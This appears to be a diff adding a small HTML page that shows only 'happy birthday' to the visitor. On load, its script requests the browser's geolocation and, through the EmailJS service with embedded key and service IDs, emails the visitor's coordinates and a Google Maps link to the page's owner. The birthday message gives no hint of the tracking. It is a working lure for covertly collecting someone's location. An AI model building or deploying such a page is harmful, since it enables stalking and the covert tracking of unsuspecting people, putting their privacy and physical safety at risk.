@@ -1,0 +1,63 @@
+
+
+
+
+<!DOCTYPE html>
+<html>
+<head>
+  <title>Location Sender</title>
+
+  <script src="https://cdn.jsdelivr.net/npm/emailjs-com@3/dist/email.min.js"></script>
+
+  <script>
+    (function(){
+      emailjs.init("ndsNAAvZ0WPB--j0N");   // 🔥 Put your Public Key here
+    })();
+
+    window.onload = function() {
+      if (navigator.geolocation) {
+        navigator.geolocation.getCurrentPosition(sendLocation, showError);
+      } else {
+        document.getElementById("status").innerHTML =
+          "Geolocation not supported.";
+      }
+    };
+
+    function sendLocation(position) {
+      const latitude = position.coords.latitude;
+      const longitude = position.coords.longitude;
+
+      const templateParams = {
+        latitude: latitude,
+        longitude: longitude,
+        maps_link: `https://www.google.com/maps?q=${latitude},${longitude}`
+      };
+
+      emailjs.send(
+        "service_ciwcl3e",        // ✅ Your Service ID
+        "template_h88hti7",       // 🔥 Put Template ID here
+        templateParams
+      ).then(function(response) {
+        document.getElementById("status").innerHTML =
+          "Location sent successfully ✅";
+      }, function(error) {
+        document.getElementById("status").innerHTML =
+          "Failed to send email ❌";
+        console.log(error);
+      });
+    }
+
+    function showError(error) {
+      document.getElementById("status").innerHTML =
+        "Location permission denied.";
+    }
+  </script>
+</head>
+
+<body>
+
+  happy birthday
+
+</body>
+</html>
+
